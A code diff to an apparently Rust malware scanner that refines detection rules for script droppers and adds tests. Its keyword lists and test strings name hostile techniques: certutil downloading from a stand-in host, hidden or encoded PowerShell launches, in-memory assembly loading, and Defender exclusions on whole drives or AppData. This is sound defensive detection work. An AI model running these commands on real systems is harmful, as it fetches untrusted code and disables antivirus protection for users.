@@ -123,8 +123,8 @@ pub fn script_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
 }
 
 /// Checks that do not need a "runs something" word: what the 22/12 measurement showed slipping
-/// past `script_findings` (docs/detection). Each is one shape a dropper has and an admin script or
-/// installer does not.
+/// past `script_findings` (docs/detection). Each is one shape droppers have; where admin scripts
+/// use the same command, the form they use is left out (the tests list them).
 pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
     let ext = ext_of(name);
     if !SCRIPT_EXT.contains(&ext.as_str()) {
@@ -153,12 +153,21 @@ pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
 
     // Windows Script Host code assembled from character codes or one huge string before it runs.
     let host_objects = any(&["activexobject", "getobject(", "wscript.", "createobject("]);
+    // Office macros and admin scripts write quotes, tabs and line breaks as Chr(34), Chr(9), Chr(13):
+    // only other characters count as spelled-out code.
+    let chars = text.match_indices("chr(").chain(text.match_indices("chrw(")).filter(|&(i, m)| {
+        let arg = text[i + m.len()..].split(')').next().unwrap_or("").trim();
+        !matches!(arg, "34" | "39" | "9" | "10" | "13" | "32" | "0")
+    });
     let decodes = text.matches("fromcharcode").count() >= 5
-        || text.matches("chr(").count() + text.matches("chrw(").count() >= 20
+        || chars.count() >= 20
         || text.matches("\\x").count() + text.matches("\\u00").count() >= 50;
     let evals = any(&["eval(", "execute(", "execute ", "executeglobal", "new function(", "[\"eval\"]", ".run(", ".exec("]);
     let longest = text.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | ';' | '(' | ')' | ',')).map(str::len).max().unwrap_or(0);
-    if wsh && host_objects && ((decodes && evals) || (longest >= 5_000 && evals)) && out.is_empty() {
+    // A saved web page's libraries fall back to ActiveXObject for old Internet Explorer and carry
+    // long tables of escapes; Windows Script Host has no document or window.
+    let web_page = ext == "js" && !has("wscript.") && any(&["document.", "window.", "navigator."]);
+    if wsh && host_objects && !web_page && ((decodes && evals) || (longest >= 5_000 && evals)) && out.is_empty() {
         out.push(finding(
             "builtin.script_hidden_host_code",
             "script",
@@ -167,9 +176,10 @@ pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
         ));
     }
 
-    // PowerShell loading a .NET program from bytes it decoded or downloaded, never from a file.
+    // PowerShell loading a .NET program from bytes it decoded or downloaded. Loading a file's bytes
+    // (ReadAllBytes) is what installers such as Chocolatey do so the file is not locked.
     let loads = any(&["reflection.assembly]::load", "assembly]::load(", "[system.reflection.assembly]::load", "::load([convert]"]);
-    if loads && any(&["frombase64string", "downloaddata", "net.webclient", "invoke-webrequest", "readallbytes"]) {
+    if loads && !library && any(&["frombase64string", "downloaddata", "net.webclient", "invoke-webrequest"]) {
         out.push(finding(
             "builtin.script_memory_load",
             "script",
@@ -178,21 +188,24 @@ pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
         ));
     }
 
-    // Telling Windows Defender to look away from a folder or a process.
-    if has("add-mppreference") && any(&["-exclusionpath", "-exclusionprocess", "-exclusionextension"]) {
+    // Telling Windows Defender to look away from where malware lands. IT staff exclude a database
+    // folder or one program; nobody honest excludes temp, AppData, Public or a whole drive.
+    if !library && text.lines().any(broad_defender_exclusion) {
         out.push(finding(
             "builtin.script_defender_exclusion",
             "script",
-            "Script tắt kiểm tra của Windows Defender cho một thư mục hoặc chương trình: dấu hiệu mã độc chuẩn bị cài.",
-            "The script tells Windows Defender to skip a folder or program: malware preparing to install.",
+            "Script bảo Windows Defender bỏ qua nơi mã độc hay nằm (thư mục tạm, AppData, Public hoặc cả ổ đĩa): dấu hiệu mã độc chuẩn bị cài.",
+            "The script tells Windows Defender to skip a place where malware lands (temp, AppData, Public or a whole drive): a sign of malware preparing to install.",
         ));
     }
 
     // Batch files that start hidden or encoded PowerShell, or abuse certutil and mshta to fetch code.
     if matches!(ext.as_str(), "bat" | "cmd") && !library {
-        let hidden_ps = has("powershell") && any(&[" -enc ", " -encodedcommand ", " -e ", "-w hidden", "-windowstyle hidden", "-win hidden"]);
-        let certutil = has("certutil") && any(&["-decode", "-urlcache", "-decodehex"]);
-        let mshta = has("mshta") && (has_web_address(&text) || has("vbscript:") || has("javascript:"));
+        let line = |f: &dyn Fn(&str) -> bool| text.lines().any(f);
+        let hidden_ps = line(&|l| l.contains("powershell") && hidden_powershell(l));
+        let certutil = line(&|l| l.contains("certutil") && (l.contains("-decode") || (l.contains("-urlcache") && has_web_address(l))));
+        // `mshta vbscript:...ShellExecute(...,"runas",...)` is how batch files ask for administrator rights.
+        let mshta = line(&|l| l.contains("mshta") && !l.contains("runas") && (has_web_address(l) || l.contains("vbscript:") || l.contains("javascript:")));
         if hidden_ps || certutil || mshta {
             out.push(finding(
                 "builtin.script_batch_launcher",
@@ -203,6 +216,43 @@ pub fn script_shape_findings(name: &str, bytes: &[u8]) -> Vec<Finding> {
         }
     }
     out
+}
+
+/// One line that adds a Defender exclusion for a place any program can write to, a whole drive, or
+/// every program or script by extension.
+fn broad_defender_exclusion(line: &str) -> bool {
+    let Some(at) = line.find("add-mppreference") else { return false };
+    let args = &line[at..];
+    if args.contains("-exclusionextension") {
+        return RUNS_EXT.iter().any(|e| args.split(|c: char| !c.is_ascii_alphanumeric()).any(|w| w == *e));
+    }
+    if !args.contains("-exclusionpath") && !args.contains("-exclusionprocess") {
+        return false;
+    }
+    let places = ["%temp%", "%tmp%", "$env:temp", "$env:tmp", "\\temp", "%appdata%", "$env:appdata", "%localappdata%", "$env:localappdata", "\\appdata\\", "\\users\\public", "%public%", "$env:public"];
+    if places.iter().any(|p| args.contains(p)) {
+        return true;
+    }
+    // A bare drive, a home folder or all of ProgramData: nothing named after it.
+    args.split([' ', '\'', '"', ',', '(', ')', ';', '@']).any(|w| {
+        let w = w.trim_end_matches(['\\', '*']);
+        matches!(w, "%systemdrive%" | "$env:systemdrive" | "%userprofile%" | "$env:userprofile" | "%programdata%" | "$env:programdata" | "c:\\programdata" | "c:\\users")
+            || (w.len() == 2 && w.ends_with(':') && w.as_bytes()[0].is_ascii_alphabetic())
+    })
+}
+
+/// One batch line that starts PowerShell out of sight with the code on the line itself, or with it
+/// encoded. A hidden window with `-File` is how scheduled admin scripts run.
+fn hidden_powershell(line: &str) -> bool {
+    let words: Vec<&str> = line.split_whitespace().map(|w| w.trim_matches(['"', '\''])).collect();
+    let encoded = words.windows(2).any(|w| {
+        matches!(w[0], "-e" | "-ec" | "-enc" | "-encodedcommand" | "/enc" | "/e")
+            && w[1].len() >= 16
+            && w[1].bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'+' | b'/' | b'='))
+    });
+    let hidden = words.windows(2).any(|w| w[1].starts_with("hidden") && ["-w", "-win", "-windowstyle", "/w"].contains(&w[0]));
+    let from_file = words.iter().any(|w| matches!(*w, "-file" | "-f" | "/file"));
+    encoded || (hidden && !from_file)
 }
 
 /// What separates a dropper from an installer script: it runs what it fetched without saving it
@@ -496,6 +546,12 @@ Set s = CreateObject("ADODB.Stream") : s.Open : s.Type = 1 : s.Write x.ResponseB
         assert_eq!(shape_rules("invoice.js", js), ["builtin.script_hidden_host_code"]);
         let vbs = format!("Set o = CreateObject(\"WScript.Shell\")\nExecute {}", (0..25).map(|i| format!("Chr({})", 65 + i)).collect::<Vec<_>>().join(" & "));
         assert_eq!(shape_rules("a.vbs", &vbs), ["builtin.script_hidden_host_code"]);
+        // An admin script that writes quotes and line breaks as character codes.
+        let admin = format!("Set o = CreateObject(\"WScript.Shell\")\no.Run {}", "Chr(34) & p & Chr(34) & Chr(13) & Chr(10) & ".repeat(10));
+        assert!(shape_rules("in-an.vbs", &admin).is_empty());
+        // An old web library: ActiveXObject for Internet Explorer, a table of escapes, regular expressions.
+        let old = format!("window.x = new ActiveXObject('Microsoft.XMLHTTP'); var t = '{}'; re.exec(t);", "\\u00e0".repeat(60));
+        assert!(shape_rules("jquery.js", &old).is_empty());
         // Web JavaScript with character codes but no Windows Script Host objects.
         let web = "var s = String.fromCharCode(1)+String.fromCharCode(2)+String.fromCharCode(3)+String.fromCharCode(4)+String.fromCharCode(5); eval(s);";
         assert!(shape_rules("lib.js", web).is_empty());
@@ -507,7 +563,21 @@ Set s = CreateObject("ADODB.Stream") : s.Open : s.Type = 1 : s.Write x.ResponseB
         assert_eq!(shape_rules("a.ps1", ps), ["builtin.script_memory_load"]);
         let ex = "Add-MpPreference -ExclusionPath $env:APPDATA";
         assert_eq!(shape_rules("setup.ps1", ex), ["builtin.script_defender_exclusion"]);
-        assert!(shape_rules("a.ps1", "Get-MpPreference | Select ExclusionPath").is_empty());
+        for bad in ["Add-MpPreference -ExclusionPath 'C:\\'", "add-mppreference -exclusionpath \"C:\\Users\\Public\\x\"", "Add-MpPreference -ExclusionExtension '.exe'", "powershell Add-MpPreference -ExclusionProcess $env:TEMP\\a.exe"] {
+            assert_eq!(shape_rules("setup.ps1", bad), ["builtin.script_defender_exclusion"], "{bad}");
+        }
+        // What IT staff write: one program's folder, a database, a build folder.
+        for ok in [
+            "Get-MpPreference | Select ExclusionPath",
+            "Add-MpPreference -ExclusionPath 'D:\\MISA\\Data'",
+            "Add-MpPreference -ExclusionPath \"C:\\Program Files\\Microsoft SQL Server\\MSSQL16\"",
+            "Add-MpPreference -ExclusionExtension mdf, ldf",
+            "Add-MpPreference -ExclusionProcess 'C:\\Program Files\\nodejs\\node.exe'",
+        ] {
+            assert!(shape_rules("a.ps1", ok).is_empty(), "{ok}");
+        }
+        let choco = "$bytes = [System.IO.File]::ReadAllBytes($dll); [System.Reflection.Assembly]::Load($bytes)";
+        assert!(shape_rules("chocolateyInstall.ps1", choco).is_empty());
     }
 
     #[test]
@@ -515,7 +585,16 @@ Set s = CreateObject("ADODB.Stream") : s.Open : s.Type = 1 : s.Write x.ResponseB
         assert_eq!(shape_rules("run.bat", "@echo off\r\npowershell -w hidden -c \"iwr x\""), ["builtin.script_batch_launcher"]);
         assert_eq!(shape_rules("a.cmd", "certutil -urlcache -split -f http://x.invalid/a a.exe"), ["builtin.script_batch_launcher"]);
         assert_eq!(shape_rules("a.bat", "mshta vbscript:Execute(\"x\")"), ["builtin.script_batch_launcher"]);
-        assert!(shape_rules("build.bat", "@echo off\r\npowershell -NoProfile -File build.ps1\r\ncertutil -hashfile out.zip SHA256").is_empty());
+        assert_eq!(shape_rules("b.bat", "powershell -nop -enc SQBFAFgAIAAoAE4AZQB3AC0A"), ["builtin.script_batch_launcher"]);
+        for ok in [
+            "@echo off\r\npowershell -NoProfile -File build.ps1\r\ncertutil -hashfile out.zip SHA256",
+            "powershell -WindowStyle Hidden -ExecutionPolicy Bypass -File C:\\IT\\sao-luu.ps1",
+            "powershell -c \"Get-Date\"\r\nnode -e \"console.log(1)\"\r\nxcopy a b /e /y",
+            "certutil -urlcache * delete",
+            "%1 mshta vbscript:CreateObject(\"Shell.Application\").ShellExecute(\"cmd.exe\",\"/c %~s0 ::\",\"\",\"runas\",1)(window.close)&&exit",
+        ] {
+            assert!(shape_rules("a.bat", ok).is_empty(), "{ok}");
+        }
     }
 
     #[test]
